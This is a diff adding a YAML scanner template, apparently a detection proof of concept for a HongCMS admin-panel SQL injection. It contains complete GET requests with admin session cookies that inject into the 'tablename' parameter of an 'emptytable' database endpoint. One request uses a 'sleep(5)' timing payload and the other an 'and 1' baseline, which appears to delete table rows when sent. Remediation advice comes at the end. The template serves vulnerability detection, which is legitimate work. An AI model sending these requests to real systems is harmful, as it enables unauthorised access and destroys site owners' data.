@@ -1,0 +1,73 @@
+Id:
+VulnIde: 'vuln-Tss-0234-2'
+Name: 'HongCMS 后台注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/admin/index.php/database/operate?dbaction=emptytable&tablename=hong_acat`+where+cat_id=2+and+1;%23'
+    Headers: |-
+      Cookie: PHPSESSID=mond1i21lhdga3uu95dl55t9756; history=%5B%7B%22name%22%3A%22bbbbbbbbbbbbb%22%2C%22pic%22%3A%22%2Fa%22%2C%22link%22%3A%22%2Fdetail%2F%3F3.html%22%2C%22part%22%3A%22%E7%AC%AC1%E9%9B%86%22%7D%5D; G83uI01naUG3safe=44e720c8d1e94fc28e9827da10cc85ae; 44e720c8d1e94fc28e9827da10cc85ae=79a6095ed8d78b560b2fe814991f1ftfe; G83uI01naUG3admin=5e7a4183c9672399dedfab3436859c0e; G83uI01naUG3backinfos=0*0*0*0*0*0*0
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/admin/index.php/database/operate?dbaction=emptytable&tablename=hong_acat`+where+cat_id=2+and+sleep(5);%23'
+    Headers: |-
+      Cookie: PHPSESSID=mond1i21lhdga3uu95dl55t9756; history=%5B%7B%22name%22%3A%22bbbbbbbbbbbbb%22%2C%22pic%22%3A%22%2Fa%22%2C%22link%22%3A%22%2Fdetail%2F%3F3.html%22%2C%22part%22%3A%22%E7%AC%AC1%E9%9B%86%22%7D%5D; G83uI01naUG3safe=44e720c8d1e94fc28e9827da10cc85ae; 44e720c8d1e94fc28e9827da10cc85ae=79a6095ed8d78b560b2fe814991f1ftfe; G83uI01naUG3admin=5e7a4183c9672399dedfab3436859c0e; G83uI01naUG3backinfos=0*0*0*0*0*0*0
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】# HongCMS 后台注入漏洞
+
+  更新时间：2024-02-26
+
+  漏洞编号：
+
+  漏洞说明：
+
+  漏洞特征：
+
+  验证脚本：HTTP
+
+
+  GET /admin/index.php/database/operate?dbaction=emptytable&tablename=hong_acat`+where+cat_id=2+and+sleep(5);%23 HTTP/1.1
+  Upgrade-Insecure-Requests: 1
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Cookie: PHPSESSID=mond1i21lhdga3uu95dl55t9756; history=%5B%7B%22name%22%3A%22bbbbbbbbbbbbb%22%2C%22pic%22%3A%22%2Fa%22%2C%22link%22%3A%22%2Fdetail%2F%3F3.html%22%2C%22part%22%3A%22%E7%AC%AC1%E9%9B%86%22%7D%5D; G83uI01naUG3safe=44e720c8d1e94fc28e9827da10cc85ae; 44e720c8d1e94fc28e9827da10cc85ae=79a6095ed8d78b560b2fe814991f1ftfe; G83uI01naUG3admin=5e7a4183c9672399dedfab3436859c0e; G83uI01naUG3backinfos=0*0*0*0*0*0*0
+  Connection: close
+
+  响应代码特征：200
+
+  响应内容特征：
+
+  上传文件定位：
+
+  验证文件来源：公众号：渗透安全HackTwo
+  【判定依据（耗时基线）】第二步带延时 payload（`sleep(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-3679）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
